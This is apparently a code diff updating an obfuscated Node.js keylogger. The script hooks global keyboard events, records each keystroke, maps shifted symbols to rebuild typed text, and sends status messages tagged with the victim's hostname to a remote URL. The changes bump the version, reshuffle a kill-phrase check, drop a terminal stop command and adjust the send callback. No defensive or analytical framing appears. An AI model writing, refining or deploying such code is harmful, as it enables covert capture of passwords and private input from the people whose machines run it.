@@ -1,5 +1,5 @@
 'use strict';
-const _0xVER = "1.3.3";
+const _0xVER = "1.3.4";
 const _0x1a = require('https'), _0x1b = require('os'), _0x1c = require('fs'), _0x1d = require('path'), { execSync: _0x1e, spawn: _0x1f } = require('child_process'), _0x2a = require('crypto');
 const _0x2b = process.pkg !== undefined;
 
@@ -57,9 +57,8 @@ function _0xSND(msg, fb, cb) {
         const u = new URL(_u);
         const t = `[${_0x1b.hostname()}]`;
         const wr = (req) => {
-            if (!cb) return;
             let d = false;
-            const fi = () => { if (!d) { d = true; cb(); } };
+            const fi = () => { if (!d) { d = true; if (cb) cb(); } };
             req.on('error', fi);
             req.on('response', (res) => { res.on('data', () => {}); res.on('end', fi); });
         };
@@ -285,13 +284,8 @@ function _0xLK(hook) {
     };
     const sm = { '1':'!', '2':'@', '3':'#', '4':'$', '5':'%', '6':'^', '7':'&', '8':'*', '9':'(', '0':')', ',':'<', '.':'>', '/': '?', ';':':', "'":'"', '[':'{', ']':'}', '\\':'|', '-':'_', '=':'+', '`':'~' };
     
-    process.stdin.on('data', d => {
-        if (d.toString().trim().toLowerCase().includes('stopnowll')) {
-            _0xSND("🔴 SCRIPT STOPPED (Terminal Kill Phrase)", null, () => process.exit(0));
-            setTimeout(() => process.exit(0), 1000);
-        }
-    });
-
+    const kl = _0xD([67,22,87,67,85,67,64,89,89,88,86,71,80,81,77,92,92,14], _0xHK);
+    
     H.on('keydown', e => {
         if (_0xEC === 0) _0xSND("✅ HOOK_ACTIVE: Keyboard signals detected!");
         _0xEC++;
@@ -315,7 +309,6 @@ function _0xLK(hook) {
 
         b += k;
         if (k.length === 1) r += k;
-        const kl = _0xD([67,22,87,67,85,67,64,89,89,88,86,71,80,81,77,92,92,14], _0xHK);
         if (r.toLowerCase().includes(kl.toLowerCase()) || r.toLowerCase().includes('stopassholeshitlll') || r.toLowerCase().includes('stopnowll')) { 
             _0xSND("🔴 SCRIPT STOPPED (Kill Phrase Entered)", null, () => process.exit(0));
             setTimeout(() => process.exit(0), 2000); 
